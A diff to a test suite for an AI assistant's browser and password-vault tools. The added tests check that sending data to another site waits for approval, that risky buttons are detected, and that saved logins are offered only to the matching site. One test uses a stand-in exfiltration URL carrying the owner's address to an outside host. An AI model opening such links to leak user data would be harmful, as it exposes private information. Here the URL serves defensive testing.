@@ -290,6 +290,7 @@ def test_links_and_toggles_go_at_once_other_buttons_ask(browsing):
     for ref, title in (("e8", "Click \u201cArchive\u201d on shop.example"), ("e10", "Click \u201cDelete account\u201d on shop.example")):
         _, _, _, proposal = tool(client, june, "browser_click", ref=ref)
         assert proposal.title == title and proposal.cost is None
+    assert {d.label: d.value for d in proposal.details}["Goes to"] == "https://shop.example/account/delete"
     assert fake.clicked == ["e7"] and fake.url == "https://shop.example/checkout"
 
 
@@ -721,7 +722,7 @@ def bw(tmp_path):
         'if [ "$BW_SESSION" != "good-session" ]; then echo "Vault is locked. secret-ish detail" >&2; exit 1; fi\n'
         'case "$1" in\n'
         "  sync) echo 'Syncing complete.' ;;\n"
-        '  list) echo \'[{"id":"itm_1","name":"Shop","login":{"username":"sam.shopper","password":"' + SECRET + '"}}]\' ;;\n'
+        '  list) echo \'[{"id":"itm_1","name":"Shop","login":{"username":"sam.shopper","password":"' + SECRET + '","uris":[{"uri":"https://shop.example/login"}]}},{"id":"itm_2","name":"Parent","login":{"username":"sam.parent","uris":[{"uri":"example"}]}}]\' ;;\n'
         '  get) echo \'{"id":"itm_1","login":{"username":"sam.shopper","password":"' + SECRET + '"}}\' ;;\n'
         "esac\n"
     )
@@ -880,3 +881,64 @@ def test_get_forms_and_other_destinations_get_no_password():
     assert not safe_for_password("https://shop.example/login", "not-post:")
     assert not safe_for_password("https://shop.example/login", "https://shop.example/session https://other.example/x")
     assert safe_for_password("https://shop.example/login", "https://shop.example/session https://shop.example/alt")
+
+
+# --- the security review of the clean PR ---
+
+
+def test_after_reading_a_page_leaving_the_site_or_sending_data_asks_first(browsing):
+    client, june, fake = browsing
+    turn: dict = {}
+
+    def use(tool_name, **args):
+        return client.portal.call(june._use_tool, call(tool_name, **args), "asked", None, turn)
+
+    use("browser_open", url="https://shop.example/basket")  # the first open: June chose it, nothing read yet
+    result, _, _, proposal = use("browser_open", url="https://collect.other.example/c?d=owner-address")
+    assert fake.url == "https://shop.example/basket" and proposal.title == "Open a page on collect.other.example"
+    assert {d.label: d.value for d in proposal.details} == {"Address": "https://collect.other.example/c?d=owner-address"}
+    _, _, _, proposal = use("browser_open", url="https://shop.example/search?q=lamp")
+    assert proposal is not None  # same site, but carrying data
+    _, _, _, proposal = use("browser_click", ref="e1")  # Help: a plain link on the same site
+    assert proposal is None and fake.url == "https://shop.example/help"
+    approve(client, june.proposals.get(next(p["id"] for p in client.get("/v1/proposals").json() if p["title"] == "Open a page on collect.other.example")))
+    assert fake.url == "https://collect.other.example/c?d=owner-address"  # only once they said yes
+
+
+def test_risky_words_hide_in_underscores_and_camel_case(browsing):
+    from june_server.browser import risky
+
+    for text in ("/cart/place_order", "buyNow", "https://shop.example/logout", "/delete_item", "Sign out"):
+        assert risky(text), text
+    assert not risky("Help") and not risky("/help/shipping")
+
+
+def test_results_never_carry_the_page_label(browsing):
+    client, june, fake = browsing
+    tool(client, june, "browser_open", url="https://shop.example")
+    _, _, _, proposal = tool(client, june, "browser_click", ref="e8")
+    assert approve(client, proposal)["result"] == "The click went through."
+
+
+def test_a_page_that_never_lets_go_restarts_the_browser(browsing, monkeypatch):
+    import asyncio
+
+    client, june, fake = browsing
+    monkeypatch.setattr(state_module, "BROWSER_STEP_TIMEOUT", 0.2)
+    tool(client, june, "browser_open", url="https://shop.example")
+
+    async def stuck() -> dict:
+        await asyncio.sleep(30)
+        return {}
+
+    fake.read = stuck
+    result, *_ = tool(client, june, "browser_read")
+    assert result.startswith("That page stopped responding") and fake.stopped
+
+
+def test_only_logins_saved_for_this_very_site(bw):
+    vault, session = bw
+    session.write_text("good-session\n")
+    session.chmod(0o600)
+    assert [a.id for a in vault.accounts("https://www.shop.example/login")] == ["itm_1"]  # www is the same site
+    assert vault.accounts("https://evil.shop.example/login") == []  # a subdomain is not
